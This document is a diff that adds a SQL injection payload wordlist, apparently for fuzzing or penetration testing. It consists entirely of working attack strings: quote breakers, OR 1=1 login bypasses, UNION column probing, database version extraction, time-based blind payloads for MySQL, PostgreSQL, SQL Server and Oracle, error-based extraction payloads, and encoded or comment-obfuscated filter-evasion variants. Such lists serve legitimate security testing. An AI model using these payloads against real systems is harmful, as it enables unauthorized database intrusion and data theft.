@@ -1,0 +1,68 @@
+''
+'))
+"))
+' OR 1=1-- -
+" OR 1=1-- -
+') OR ('1'='1
+") OR ("1"="1
+' OR 'a'='a
+' OR ''='
+1 OR 1=1
+1' AND '1'='1
+1' AND '1'='2
+1 AND 1=1
+' AND 1=1-- -
+' AND 1=2-- -
+admin'-- -
+admin' #
+' OR 1=1#
+' OR 1=1/*
+' ORDER BY 1-- -
+' ORDER BY 5-- -
+' ORDER BY 20-- -
+' ORDER BY 100-- -
+1 ORDER BY 100
+' UNION SELECT NULL-- -
+' UNION SELECT NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL-- -
+' UNION SELECT NULL,NULL,NULL,NULL-- -
+' UNION ALL SELECT NULL-- -
+1 UNION SELECT NULL,NULL-- -
+' UNION SELECT @@version-- -
+' UNION SELECT version()-- -
+' UNION SELECT sqlite_version()-- -
+' UNION SELECT banner FROM v$version-- -
+' AND SLEEP(5)-- -
+1 AND SLEEP(5)
+' OR SLEEP(5)-- -
+'XOR(SLEEP(5))XOR'
+' AND (SELECT 1 FROM (SELECT SLEEP(5))a)-- -
+'; SELECT pg_sleep(5)-- -
+' || pg_sleep(5)-- -
+'; WAITFOR DELAY '0:0:5'-- -
+1; WAITFOR DELAY '0:0:5'
+' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
+' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -
+' AND UPDATEXML(1,CONCAT(0x7e,user()),1)-- -
+' AND 1=CAST(version() AS int)-- -
+' AND 1=CONVERT(int,@@version)-- -
+' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT user FROM dual))-- -
+' AND SUBSTRING(version(),1,1)='5
+' AND ASCII(SUBSTRING((SELECT current_user),1,1))>64-- -
+'||'x
+'+'x
+' 'x
+%27
+%2527
+%bf%27
+'/**/OR/**/1=1-- -
+'%09OR%091=1-- -
+1/0
+1'1
+1 exec sp_helpdb
+1,1
+2-1
+';--
+") --
+' GROUP BY 1-- -
+' HAVING 1=1-- -
